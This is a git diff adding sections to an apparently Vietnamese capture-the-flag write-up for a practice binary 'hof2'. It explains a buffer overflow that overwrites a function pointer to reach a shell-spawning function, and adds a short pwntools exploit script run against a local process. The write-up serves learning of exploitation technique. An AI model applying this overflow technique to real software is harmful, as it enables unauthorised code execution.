@@ -66,4 +66,37 @@ Ta có 1 hàm tạo shell trong chương trình:
 
 <img width="846" height="322" alt="image" src="https://github.com/user-attachments/assets/374f7fff-9034-429e-87b9-b5136f7e9e05" />
 
+## Mitigation
+
+<img width="732" height="263" alt="image" src="https://github.com/user-attachments/assets/395d6570-3335-4fef-a784-3d3aa6a70561" />
+
+Vì No PIE nên địa chỉ binary tĩnh. 
+
+## Khai thác
+
+<img width="756" height="275" alt="image" src="https://github.com/user-attachments/assets/21add0e4-2b43-4600-a48b-a8215fc141dc" />
+
+Vị trí chứa `cat_action` nằm dưới buffer 0x208 BYTES. 
+
+Vì có lỗ hổng *buffer overflow* không giới hạn nên ta có thể ghi đè hàm `human_action()` vào.
+Sau đó gọi `animal_say()` để chuyển hướng đến `human_action()` tạo shell.
+
+## Script python
+
+    #!/usr/bin/env python3
+    from pwn import * 
+    context.binary=exe=ELF('./hof2',checksec=False)
+    p=process(exe.path)
+    
+    payload=b'A'*0x208
+    payload+=p64(exe.sym['human_action'])
+    p.sendlineafter(b'>',b'1')
+    p.sendlineafter(b'Name of your new cat:',payload)
+    
+    p.sendlineafter(b'Its age:',b'1')
+    p.sendlineafter(b'>',b'3')
+    p.sendlineafter(b'Index:',b'0')
+    
+    p.interactive()
+
 
